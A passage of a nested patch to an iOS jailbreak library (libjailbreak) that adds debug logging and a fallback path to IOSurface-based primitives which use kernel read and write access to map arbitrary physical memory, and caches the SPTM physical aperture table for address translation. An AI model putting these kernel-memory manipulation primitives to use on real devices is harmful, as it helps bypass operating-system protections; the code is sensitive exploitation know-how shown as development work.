@@ -15691,8 +16101,7 @@ index 96dafdb..3c15b5d 100644
 +        if (aligned <= va) break;
 +        va = aligned;
 +        continue;
-     }
--    return va;
++    }
 +
 +    skip_64gb: {
 +        uint64_t next = va + TT_L1_SIZE;
@@ -15701,7 +16110,8 @@ index 96dafdb..3c15b5d 100644
 +        if (aligned <= va) break;
 +        va = aligned;
 +        continue;
-+    }
+     }
+-    return va;
 +    }
 +
 +    free(l3_table);
@@ -16417,11 +16827,167 @@ index e3da3c7..60e557c 100644
          @{
              @"name": @"libgrabkernel2",
              @"file": @"LICENSE_libgrabkernel2"
+diff --git a/BaseBin/libjailbreak/src/primitives_IOSurface.m b/BaseBin/libjailbreak/src/primitives_IOSurface.m
+index 5a71458..8d20809 100644
+--- a/BaseBin/libjailbreak/src/primitives_IOSurface.m
++++ b/BaseBin/libjailbreak/src/primitives_IOSurface.m
+@@ -4,6 +4,7 @@
+ #import "kernel.h"
+ #import "util.h"
+ #import <Foundation/Foundation.h>
++#include <stdio.h>
+ #import <IOSurface/IOSurfaceRef.h>
+ #import <CoreGraphics/CoreGraphics.h>
+ #import <mach-o/dyld.h>
+@@ -16,26 +17,42 @@ uint64_t IOSurfaceRootUserClient_get_surfaceClientById(uint64_t rootUserClient,
+ 
+ uint64_t IOSurfaceClient_get_surface(uint64_t surfaceClient)
+ {
+-	return kread_ptr(surfaceClient + 0x40);
++	uint64_t surface = kread_ptr(surfaceClient + 0x40);
++	fprintf(stderr, "[IOSurface] client=0x%llx -> surface=0x%llx\n", surfaceClient, surface);
++	fflush(stderr);
++	return surface;
+ }
+ 
+ uint64_t IOSurfaceSendRight_get_surface(uint64_t surfaceSendRight)
+ {
++	uint64_t surface = 0;
+ 	if (gPrimitives.krwMinSafeReadSize > 0x8) {
+ 		uint32_t zoneSize = 0x30;
+ 		uint64_t readOffset = zoneSize - gPrimitives.krwMinSafeReadSize;
+ 
+ 		uint8_t buf[gPrimitives.krwMinSafeReadSize];
+-		kreadbuf(surfaceSendRight + readOffset, &buf[0], gPrimitives.krwMinSafeReadSize);
+-		return UNSIGN_PTR(*(uint64_t *)(&buf[0x18 - readOffset]));
++		int rc = kreadbuf(surfaceSendRight + readOffset, &buf[0], gPrimitives.krwMinSafeReadSize);
++		surface = UNSIGN_PTR(*(uint64_t *)(&buf[0x18 - readOffset]));
++		fprintf(stderr, "[IOSurface] sendRight=0x%llx safe_rc=%d readOff=0x%llx -> surface=0x%llx raw=0x%llx\n",
++			surfaceSendRight, rc, readOffset, surface,
++			*(uint64_t *)(&buf[0x18 - readOffset]));
++		fflush(stderr);
++		return surface;
+ 	} else {
+-		return kread_ptr(surfaceSendRight + 0x18);
++		surface = kread_ptr(surfaceSendRight + 0x18);
++		fprintf(stderr, "[IOSurface] sendRight=0x%llx -> surface=0x%llx\n", surfaceSendRight, surface);
++		fflush(stderr);
++		return surface;
+ 	}
+ }
+ 
+ uint64_t IOSurface_get_ranges(uint64_t surface)
+ {
+-	return kread_ptr(surface + koffsetof(IOSurface, ranges));
++	uint64_t ranges = kread_ptr(surface + koffsetof(IOSurface, ranges));
++	fprintf(stderr, "[IOSurface] surface=0x%llx ranges_off=0x%llx -> ranges=0x%llx\n",
++		surface, koffsetof(IOSurface, ranges), ranges);
++	fflush(stderr);
++	return ranges;
+ }
+ 
+ void IOSurface_set_ranges(uint64_t surface, uint64_t ranges)
+@@ -45,7 +62,11 @@ void IOSurface_set_ranges(uint64_t surface, uint64_t ranges)
+ 
+ uint64_t IOSurface_get_memoryDescriptor(uint64_t surface)
+ {
+-	return kread_ptr(surface + koffsetof(IOSurface, memoryDescriptor));
++	uint64_t desc = kread_ptr(surface + koffsetof(IOSurface, memoryDescriptor));
++	fprintf(stderr, "[IOSurface] surface=0x%llx desc_off=0x%llx -> desc=0x%llx\n",
++		surface, koffsetof(IOSurface, memoryDescriptor), desc);
++	fflush(stderr);
++	return desc;
+ }
+ 
+ uint64_t IOMemoryDescriptor_get_ranges(uint64_t memoryDescriptor)
+@@ -100,17 +121,27 @@ void IOSurface_set_rangeCount(uint64_t surface, uint32_t rangeCount)
+ 
+ uint64_t IOSurface_port_getSendRight(mach_port_t surfaceMachPort)
+ {
+-	uint64_t surfaceSendRight = task_get_ipc_port_kobject(task_self(), surfaceMachPort);
++	uint64_t portObj = task_get_ipc_port_kobject(task_self(), surfaceMachPort);
++	uint64_t surfaceSendRight = portObj;
++	fprintf(stderr, "[IOSurface] machPort=0x%x portObj=0x%llx IOMachPort.object_off=0x%llx minSafe=0x%x\n",
++		surfaceMachPort, portObj, koffsetof(IOMachPort, object),
++		gPrimitives.krwMinSafeReadSize);
++	fflush(stderr);
+ 	if (koffsetof(IOMachPort, object)) {
+ 		if (gPrimitives.krwMinSafeReadSize > 0x8) {
+ 			uint32_t zoneSize = koffsetof(IOMachPort, object) + 0x8; // object is the last field in IOMachPort
+ 			uint64_t readOffset = zoneSize - gPrimitives.krwMinSafeReadSize;
+ 
+ 			uint8_t buf[gPrimitives.krwMinSafeReadSize];
+-			kreadbuf(surfaceSendRight + readOffset, &buf[0], gPrimitives.krwMinSafeReadSize);
++			int rc = kreadbuf(surfaceSendRight + readOffset, &buf[0], gPrimitives.krwMinSafeReadSize);
+ 			surfaceSendRight = UNSIGN_PTR(*(uint64_t *)(&buf[gPrimitives.krwMinSafeReadSize - 0x8]));
++			fprintf(stderr, "[IOSurface] port safe_rc=%d readOff=0x%llx sendRight=0x%llx\n",
++				rc, readOffset, surfaceSendRight);
++			fflush(stderr);
+ 		} else {
+ 			surfaceSendRight = kread_ptr(surfaceSendRight + koffsetof(IOMachPort, object));
++			fprintf(stderr, "[IOSurface] port sendRight=0x%llx\n", surfaceSendRight);
++			fflush(stderr);
+ 		}
+ 	}
+ 	return surfaceSendRight;
+@@ -158,6 +189,9 @@ int IOSurface_map_withCacheMode(uint64_t pa, uint64_t size, void **uaddr, uint32
+ 	uint64_t surface = IOSurfaceSendRight_get_surface(surfaceSendRight);
+ 	uint64_t desc = IOSurface_get_memoryDescriptor(surface);
+ 	uint64_t ranges = IOMemoryDescriptor_get_ranges(desc);
++	fprintf(stderr, "[IOSurface] map pa=0x%llx size=0x%llx desc=0x%llx ranges=0x%llx minSafe=0x%x\n",
++		pa, size, desc, ranges, gPrimitives.krwMinSafeReadSize);
++	fflush(stderr);
+ 
+ 	if (gPrimitives.krwMinSafeReadSize > 0x10) {
+ 		// If the primitive we have cannot read <=0x10 bytes at a time, we need to create our own struct
+@@ -166,12 +200,26 @@ int IOSurface_map_withCacheMode(uint64_t pa, uint64_t size, void **uaddr, uint32
+ 		fakeRanges[0] = pa;
+ 		fakeRanges[1] = size;
+ 
+-		uint64_t fakeRanges_kva = phystokv(vtophys(ttep_self(), (uint64_t)fakeRanges));
+-		IOMemoryDescriptor_set_ranges(desc, fakeRanges_kva);
+-		cleanups = realloc(cleanups, ++cleanupsCount * sizeof(struct IOSurface_toCleanup));
+-		cleanups[cleanupsCount-1].descriptor = desc;
+-		cleanups[cleanupsCount-1].origRanges = ranges;
+-		cleanups[cleanupsCount-1].fakeRangesUA = fakeRanges;
++		uint64_t fakeRanges_pa = vtophys(ttep_self(), (uint64_t)fakeRanges);
++		uint64_t fakeRanges_kva = phystokv(fakeRanges_pa);
++		fprintf(stderr, "[IOSurface] fakeRanges ua=%p pa=0x%llx kva=0x%llx ttep=0x%llx\n",
++			fakeRanges, fakeRanges_pa, fakeRanges_kva, ttep_self());
++		fflush(stderr);
++		if ((fakeRanges_kva & 0xffff000000000000ULL) == 0xffff000000000000ULL) {
++			IOMemoryDescriptor_set_ranges(desc, fakeRanges_kva);
++			fprintf(stderr, "[IOSurface] set_ranges done\n");
++			fflush(stderr);
++			cleanups = realloc(cleanups, ++cleanupsCount * sizeof(struct IOSurface_toCleanup));
++			cleanups[cleanupsCount-1].descriptor = desc;
++			cleanups[cleanupsCount-1].origRanges = ranges;
++			cleanups[cleanupsCount-1].fakeRangesUA = fakeRanges;
++		} else {
++			fprintf(stderr, "[IOSurface] fakeRanges kva invalid; falling back to direct ranges writes\n");
++			fflush(stderr);
++			free(fakeRanges);
++			kwrite64(ranges, pa);
++			kwrite64(ranges+8, size);
++		}
+ 	}
+ 	else {
+ 		kwrite64(ranges, pa);
+@@ -193,6 +241,9 @@ int IOSurface_map_withCacheMode(uint64_t pa, uint64_t size, void **uaddr, uint32
+ 
+ 	IOSurfaceRef mappedSurfaceRef = IOSurfaceLookupFromMachPort(surfaceMachPort);
+ 	*uaddr = IOSurfaceGetBaseAddress(mappedSurfaceRef);
++	fprintf(stderr, "[IOSurface] lookup ref=%p base=%p flags=0x%x\n",
++		mappedSurfaceRef, *uaddr, flags);
++	fflush(stderr);
+ 	return 0;
+ }
+ 
 diff --git a/BaseBin/libjailbreak/src/translation.c b/BaseBin/libjailbreak/src/translation.c
-index ceb9dfb..4355355 100644
+index ceb9dfb..cc84f79 100644
 --- a/BaseBin/libjailbreak/src/translation.c
 +++ b/BaseBin/libjailbreak/src/translation.c
-@@ -4,34 +4,62 @@
+@@ -4,34 +4,82 @@
  #include "info.h"
  #include <errno.h>
  #include <stdio.h>
@@ -16447,8 +17013,6 @@ index ceb9dfb..4355355 100644
 -		uint64_t papt_start;
 -		uint64_t num_mappings;
 -	} sptm_papt_table[papt_table_n];
--
--	kreadbuf(papt_table, &sptm_papt_table[0], sizeof(sptm_papt_table));
 +	// The SPTM physical aperture table is fixed for the lifetime of the boot.
 +	// It is read on every translation, which is especially expensive when the
 +	// kernel read primitive is slow (e.g. ANE-based), so cache it after the
@@ -16456,12 +17020,19 @@ index ceb9dfb..4355355 100644
 +	static pthread_mutex_t cacheLock = PTHREAD_MUTEX_INITIALIZER;
 +	static struct sptm_papt_entry *cachedTable = NULL;
 +	static uint64_t cachedCount = 0;
-+
+ 
+-	kreadbuf(papt_table, &sptm_papt_table[0], sizeof(sptm_papt_table));
 +	pthread_mutex_lock(&cacheLock);
 +	if (cachedTable == NULL) {
 +		uint64_t papt_table = kread_ptr(ksymbol(libsptm_papt_ranges));
 +		uint64_t papt_table_n = kread32(kread64(ksymbol(libsptm_n_papt_ranges)));
++		fprintf(stderr, "[sptm_phystokv] build symbol_papt=0x%llx papt_table=0x%llx n_sym=0x%llx n=0x%llx\n",
++			ksymbol(libsptm_papt_ranges), papt_table,
++			ksymbol(libsptm_n_papt_ranges), papt_table_n);
++		fflush(stderr);
 +		if (papt_table == 0 || papt_table_n == 0 || papt_table_n > 4096) {
++			fprintf(stderr, "[sptm_phystokv] invalid table/count, returning 0\n");
++			fflush(stderr);
 +			pthread_mutex_unlock(&cacheLock);
 +			return 0;
 +		}
@@ -16474,10 +17045,18 @@ index ceb9dfb..4355355 100644
 +			return 0;
 +		}
 +		if (kreadbuf(papt_table, table, sizeof(*table) * papt_table_n) != 0) {
++			fprintf(stderr, "[sptm_phystokv] kreadbuf table failed\n");
++			fflush(stderr);
 +			free(table);
 +			pthread_mutex_unlock(&cacheLock);
 +			return 0;
 +		}
++		for (uint64_t dbg_i = 0; dbg_i < papt_table_n && dbg_i < 8; dbg_i++) {
++			fprintf(stderr, "[sptm_phystokv] entry[%llu] paddr=0x%llx papt=0x%llx num=0x%llx\n",
++				dbg_i, table[dbg_i].paddr_start, table[dbg_i].papt_start,
++				table[dbg_i].num_mappings);
++		}
++		fflush(stderr);
 +		cachedTable = table;
 +		cachedCount = papt_table_n;
 +	}
@@ -16494,6 +17073,12 @@ index ceb9dfb..4355355 100644
  	}
 -
 -	return 0;
++	static int missLogs = 0;
++	if (result == 0 && missLogs < 16) {
++		missLogs++;
++		fprintf(stderr, "[sptm_phystokv] miss pa=0x%llx count=0x%llx\n", pa, cachedCount);
++		fflush(stderr);
++	}
 +	pthread_mutex_unlock(&cacheLock);
 +	return result;
  }
